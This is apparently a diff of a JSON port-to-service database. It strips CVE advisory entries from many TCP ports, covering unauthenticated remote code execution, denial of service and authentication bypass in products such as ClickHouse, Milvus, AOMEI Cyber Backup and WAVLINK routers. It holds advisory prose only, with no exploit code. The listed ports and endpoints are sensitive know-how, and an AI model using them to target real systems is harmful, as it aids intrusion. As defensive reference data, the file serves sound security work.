-                    "description": "ClickHouse is an open-source column-oriented database management system that allows generating analytical data reports in real-time. A heap buffer overflow issue was discovered in ClickHouse server. An attacker could send a specially crafted payload to the native interface exposed by default on port 9000/tcp, triggering a bug in the decompression logic of Gorilla codec that crashes the ClickHouse server process. This attack does not require authentication. This issue has been addressed in ClickHouse Cloud version 23.9.2.47551 and ClickHouse versions 23.10.5.20, 23.3.18.15, 23.8.8.20, and 23.9.6.20.",
-                    "name": "CVE-2023-48704"
-                }
-            ]
+            "vulnerabilities": []
         },
         {
             "count": 0,
@@ -35629,19 +35371,6 @@
             "port": 9002,
             "protocol": "tcp",
             "vulnerabilities": []
-        },
-        {
-            "count": 1,
-            "description": "",
-            "name": "",
-            "port": 9003,
-            "protocol": "tcp",
-            "vulnerabilities": [
-                {
-                    "description": "Newforma Project Center Server (NPCS) accepts serialized .NET data via the '/ProjectCenter.rem' endpoint on 9003/tcp, allowing a remote, unauthenticated attacker to execute arbitrary code with 'NT AUTHORITY\\NetworkService' privileges. According to the recommended architecture, the vulnerable NPCS endpoint is only accessible on an internal network. To mitigate this vulnerability, restrict network access to NPCS.",
-                    "name": "CVE-2025-35051"
-                }
-            ]
         },
         {
             "count": 0,
@@ -35732,32 +35461,6 @@
             "vulnerabilities": []
         },
         {
-            "count": 1,
-            "description": "",
-            "name": "",
-            "port": 9074,
-            "protocol": "tcp",
-            "vulnerabilities": [
-                {
-                    "description": "AOMEI Cyber Backup Missing Authentication for Critical Function Remote Code Execution Vulnerability. This vulnerability allows remote attackers to execute arbitrary code on affected installations of AOMEI Cyber Backup. Authentication is not required to exploit this vulnerability. The specific flaw exists within the DaoService service, which listens on TCP port 9074 by default. The issue results from the lack of authentication prior to allowing access to functionality. An attacker can leverage this vulnerability to execute code in the context of SYSTEM. Was ZDI-CAN-26158.",
-                    "name": "CVE-2025-8611"
-                }
-            ]
-        },
-        {
-            "count": 1,
-            "description": "",
-            "name": "",
-            "port": 9075,
-            "protocol": "tcp",
-            "vulnerabilities": [
-                {
-                    "description": "AOMEI Cyber Backup Missing Authentication for Critical Function Remote Code Execution Vulnerability. This vulnerability allows remote attackers to execute arbitrary code on affected installations of AOMEI Cyber Backup. Authentication is not required to exploit this vulnerability. The specific flaw exists within the StorageNode service, which listens on TCP port 9075 by default. The issue results from the lack of authentication prior to allowing access to functionality. An attacker can leverage this vulnerability to execute code in the context of SYSTEM. Was ZDI-CAN-26156.",
-                    "name": "CVE-2025-8610"
-                }
-            ]
-        },
-        {
             "count": 0,
             "description": "Groove GLRPC",
             "name": "glrpc",
@@ -35830,21 +35533,12 @@
             "vulnerabilities": []
         },
         {
-            "count": 2,
+            "count": 0,
             "description": "HTTP alternate (Transmission, Pushgateway, Milvus)",
             "name": "http-alt",
             "port": 9091,
             "protocol": "tcp",
-            "vulnerabilities": [
-                {
-                    "description": "Milvus is an open-source vector database built for generative AI applications. Prior to 2.5.27 and 2.6.10, Milvus exposes TCP port 9091 by default, which enables authentication bypasses. The /expr debug endpoint uses a weak, predictable default authentication token derived from etcd.rootPath (default: by-dev), enabling arbitrary expression evaluation. The full REST API (/api/v1/*) is registered on the metrics/management port without any authentication, allowing unauthenticated access to all business operations including data manipulation and credential management. This vulnerability is fixed in 2.5.27 and 2.6.10.",
-                    "name": "CVE-2026-26190"
-                },
-                {
-                    "description": "Milvus through 2.6.22 and 3.0.0 contains an unauthenticated denial of service vulnerability that allows remote attackers to terminate service components by sending a crafted HTTP GET request to the management server on port 9091. Attackers can exploit the unprotected /management/stop endpoint, which bypasses REST API authentication middleware, by supplying a 'role' parameter to shut down the proxy, datanode, or querynode components, resulting in denial of service.",
-                    "name": "CVE-2026-69111"
-                }
-            ]
+            "vulnerabilities": []
         },
         {
             "count": 0,
@@ -35861,19 +35555,6 @@
             "port": 9093,
             "protocol": "tcp",
             "vulnerabilities": []
-        },
-        {
-            "count": 1,
-            "description": "",
-            "name": "",
-            "port": 9095,
-            "protocol": "tcp",
-            "vulnerabilities": [
-                {
-                    "description": "Report One MyReport Updater through 2.1.1 exposes an unauthenticated gRPC service on TCP port 9095 that allows remote attackers to redirect the SYSTEM updater by invoking the UpdateConfigReferent method. Attackers can point the updater to a malicious reference server serving modified module archives with matching MD5 digests to write files and execute code as SYSTEM.",
-                    "name": "CVE-2026-110632"
-                }
-            ]
         },
         {
             "count": 2,
@@ -36645,19 +36326,6 @@
             "vulnerabilities": []
         },
         {
-            "count": 1,
-            "description": "",
-            "name": "",
-            "port": 9675,
-            "protocol": "tcp",
-            "vulnerabilities": [
-                {
-                    "description": "In AXESS ACS (Auto Configuration Server) through 5.2.0, unsanitized user input in the TR069 API allows remote unauthenticated attackers to cause a permanent Denial of Service via crafted TR069 requests on TCP port 9675 or 7547. Rebooting does not resolve the permanent Denial of Service.",
-                    "name": "CVE-2024-56316"
-                }
-            ]
-        },
-        {
             "count": 0,
             "description": "T-Mobile Client Wakeup Message",
             "name": "client-wakeup",
@@ -36762,19 +36430,6 @@
             "vulnerabilities": []
         },
         {
-            "count": 1,
-            "description": "",
-            "name": "",
-            "port": 9882,
-            "protocol": "tcp",
-            "vulnerabilities": [
-                {
-                    "description": "The device exposes a web interface on ports TCP/3030 and TCP/9882. This web service runs lighttpd, which implements the \u201cSNORE\u201d interface. This interface is affected by a stack buffer overflow vulnerability due to insecure path parsing. An attacker with access to the LAN network interface could use a specially crafted HTTP request to exploit a buffer overflow on the modem.",
-                    "name": "CVE-2024-6198"
-                }
-            ]
-        },
-        {
             "count": 0,
             "description": "CYBORG Systems",
             "name": "cyborg-systems",
@@ -36805,19 +36460,6 @@
             "port": 9900,
             "protocol": "tcp",
             "vulnerabilities": []
-        },
-        {
-            "count": 1,
-            "description": "",
-            "name": "",
-            "port": 9902,
-            "protocol": "tcp",
-            "vulnerabilities": [
-                {
-                    "description": "When kuma-dp is configured with the Envoy admin API on a Unix domain socket, which is the default, its readiness service on TCP port 9902 - bound to all interfaces - forwards almost the entire Envoy admin API to any caller that can reach the port, with no authentication. An attacker with network access to a data plane's port 9902, for example another pod on the cluster network, can read Envoy and data plane configuration without credentials: config dumps, cluster and listener lists, stats, and the mesh trust bundle. Exposure is read-only - destructive Envoy admin actions are blocked and private keys are not exposed.",
-                    "name": "CVE-2026-18673"
-                }
-            ]
         },
         {
             "count": 0,
@@ -37513,19 +37155,6 @@
             "vulnerabilities": []
         },
         {
-            "count": 1,
-            "description": "",
-            "name": "",
-            "port": 11122,
-            "protocol": "tcp",
-            "vulnerabilities": [
-                {
-                    "description": "Sante PACS Server PG Patient Query SQL Injection Remote Code Execution Vulnerability. This vulnerability allows remote attackers to execute arbitrary code on affected installations of Sante PACS Server PG. Authentication is not required to exploit this vulnerability. The specific flaw exists within the implementation of the DICOM service, which listens on TCP port 11122 by default. When parsing the NAME element of the PATIENT record, the process does not properly validate a user-supplied string before using it to construct SQL queries. An attacker can leverage this vulnerability to execute code in the context of NETWORK SERVICE. Was ZDI-CAN-21579.",
-                    "name": "CVE-2023-51637"
-                }
-            ]
-        },
-        {
             "count": 0,
             "description": "sun cacao snmp access point",
             "name": "suncacao-snmp",
@@ -37878,32 +37507,6 @@
             "vulnerabilities": []
         },
         {
-            "count": 1,
-            "description": "",
-            "name": "",
-            "port": 12304,
-            "protocol": "tcp",
-            "vulnerabilities": [
-                {
-                    "description": "The WorkExaminer Professional server installation comes with an FTP server that is used to receive the client logs on TCP port 12304. An attacker with network access to this port can use weak hardcoded credentials to login to the FTP server and modify or read data, log files and gain remote code execution as NT Authority\\SYSTEM on the server by exchanging accessible service binaries in the WorkExaminer installation directory (e.g. 'C:\\Program File (x86)\\Work Examiner Professional Server').",
-                    "name": "CVE-2025-10639"
-                }
-            ]
-        },
-        {
-            "count": 1,
-            "description": "",
-            "name": "",
-            "port": 12306,
-            "protocol": "tcp",
-            "vulnerabilities": [
-                {
-                    "description": "An unauthenticated attacker with access to TCP port 12306 of the WorkExaminer server can exploit missing server-side authentication checks to bypass the login prompt in the WorkExaminer Professional console to gain administrative access to the WorkExaminer server and therefore all sensitive monitoring data. This includes monitored screenshots and keystrokes of all users. The WorkExaminer Professional console is used for administrative access to the server. Before access to the console is granted administrators must login. Internally, a custom protocol is used to call a respective stored procedure on the MSSQL database. The return value of the call is not validated on the server-side. Instead it is only validated client-side which allows to bypass authentication.",
-                    "name": "CVE-2025-10640"
-                }
-            ]
-        },
-        {
             "count": 0,
             "description": "Warehouse Monitoring Syst SSS",
             "name": "warehouse-sss",
@@ -37950,23 +37553,6 @@
             "port": 12865,
             "protocol": "tcp",
             "vulnerabilities": []
-        },
-        {
-            "count": 2,
-            "description": "",
-            "name": "",
-            "port": 13136,
-            "protocol": "tcp",
-            "vulnerabilities": [
-                {
-                    "description": "WAVLINK WN535M1 and WN535M3 routers running firmware prior to M35M1_V250922 contain an unauthenticated arbitrary file write vulnerability that allows remote attackers to overwrite any file on the device by sending a crafted payload to the sync_server daemon on TCP port 13136. The daemon, which runs as root and requires no authentication, accepts a 100-byte filename field in its protocol header without path canonicalization, allowing attackers to supply an absolute path and write arbitrary content to overwrite startup scripts or credential stores to achieve persistent system compromise.",
-                    "name": "CVE-2026-89009"
-                },
-                {
-                    "description": "WAVLINK WN535M1 and WN535M3 routers running firmware prior to M35M1_V250922 contain an unauthenticated OS command injection vulnerability that allows remote attackers to execute arbitrary commands as root by sending crafted filenames to the sync_server daemon on TCP port 13136. The daemon interpolates attacker-controlled filename input containing shell metacharacters into a shell command string via sprintf() and passes it to system() without sanitization, enabling root-level command execution on the device.",
-                    "name": "CVE-2026-89010"
-                }
-            ]
         },
         {
             "count": 0,
@@ -40585,23 +40171,6 @@
             "vulnerabilities": []
         },
         {
-            "count": 2,
-            "description": "",
-            "name": "",
-            "port": 38400,
-            "protocol": "tcp",
-            "vulnerabilities": [
-                {
-                    "description": "Hisense VIDAA Smart TV firmware V0000.01.00a.P0220 contains a missing authentication vulnerability in the UPnP/DLNA RenderingControl service on TCP port 38400 that allows a LAN-adjacent attacker to issue SetVolume, SetMute, and SelectPreset(FactoryDefaults) commands after a one-time DLNA pairing with no per-command authentication or session token. Attackers can send a continuous loop of unauthenticated commands to override the physical remote, change volume and mute, and reset all picture and audio calibration settings.",
-                    "name": "CVE-2026-123996"
-                },
-                {
-                    "description": "Hisense VIDAA Smart TV firmware V0000.01.00a.P0220 contains an unauthenticated denial-of-service vulnerability in the UPnP/DLNA AVTransport SOAP service that allows LAN-adjacent attackers to freeze the entire television software layer by sending a crafted SetAVTransportURI request on TCP port 38400. Attackers can exploit this flaw without credentials to render the device completely unresponsive to remote control or front-panel input, requiring a physical power cycle to restore functionality.",
-                    "name": "CVE-2026-123997"
-                }
-            ]
-        },
-        {
             "count": 0,
             "description": "Premier SQL Middleware Server",
             "name": "psqlmws",
@@ -40674,19 +40243,6 @@
             "vulnerabilities": []
         },
         {
-            "count": 1,
-            "description": "",
-            "name": "",
-            "port": 41009,
-            "protocol": "tcp",
-            "vulnerabilities": [
-                {
-                    "description": "Voltronic Power ViewPower Pro Deserialization of Untrusted Data Remote Code Execution Vulnerability. This vulnerability allows remote attackers to execute arbitrary code on affected installations of Voltronic Power ViewPower Pro. Authentication is not required to exploit this vulnerability. The specific flaw exists within the RMI interface, which listens on TCP port 41009 by default. The issue results from the lack of proper validation of user-supplied data, which can result in deserialization of untrusted data. An attacker can leverage this vulnerability to execute code in the context of SYSTEM. Was ZDI-CAN-21012.",
-                    "name": "CVE-2023-51570"
-                }
-            ]
-        },
-        {
             "count": 0,
             "description": "Foursticks QoS Protocol",
             "name": "fs-qos",
@@ -40741,19 +40297,6 @@
             "port": 41797,
             "protocol": "tcp",
             "vulnerabilities": []
-        },
-        {
-            "count": 1,
-            "description": "",
-            "name": "",
-            "port": 42000,
-            "protocol": "tcp",
-            "vulnerabilities": [
-                {
-                    "description": "This vulnerability allows network-adjacent attackers to create a denial-of-service condition on affected installations of Pioneer DMH-WT7600NEX devices. Authentication is not required to exploit this vulnerability. The specific flaw exists within the Media service, which listens on TCP port 42000 by default. The issue results from improper handling of error conditions. An attacker can leverage this vulnerability to create a denial-of-service condition on the system.",
-                    "name": "CVE-2024-23930"
-                }
-            ]
         },
         {
             "count": 0,
